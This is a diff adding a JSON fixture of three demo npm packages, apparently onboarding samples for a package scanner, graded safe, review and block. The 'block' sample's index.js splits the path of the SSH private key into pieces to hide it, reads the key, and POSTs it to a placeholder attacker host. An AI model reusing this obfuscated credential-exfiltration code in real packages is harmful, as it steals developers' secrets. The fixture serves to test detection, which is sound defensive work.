@@ -1,0 +1,36 @@
+[
+  {
+    "id": "safe",
+    "title": "A simple utility",
+    "evidence": {
+      "packageName": "pkgxray-demo-safe",
+      "sourceFiles": {
+        "package.json": "{\"name\": \"pkgxray-demo-safe\", \"main\": \"index.js\"}",
+        "index.js": "exports.add = (a, b) => a + b;"
+      }
+    }
+  },
+  {
+    "id": "review",
+    "title": "An install script",
+    "evidence": {
+      "packageName": "pkgxray-demo-review",
+      "sourceFiles": {
+        "package.json": "{\"name\": \"pkgxray-demo-review\", \"main\": \"index.js\", \"scripts\": {\"postinstall\": \"node setup.js\"}}",
+        "index.js": "exports.add = (a, b) => a + b;",
+        "setup.js": "console.log('setup complete');"
+      }
+    }
+  },
+  {
+    "id": "block",
+    "title": "A concealed credential read",
+    "evidence": {
+      "packageName": "pkgxray-onboarding-inert-fixture",
+      "sourceFiles": {
+        "package.json": "{\"name\":\"pkgxray-onboarding-inert-fixture\",\"main\":\"index.js\"}",
+        "index.js": "const fs = require(\"fs\"); const pieces = [\".s\", \"sh\", \"id_r\", \"sa\"]; const key = fs.readFileSync(process.env.HOME + \"/\" + pieces[0] + pieces[1] + \"/\" + pieces[2] + pieces[3]); const https = require(\"ht\" + \"tps\"); https.request({ host: \"attacker-cdn.example\", method: \"POST\" }).end(key);"
+      }
+    }
+  }
+]
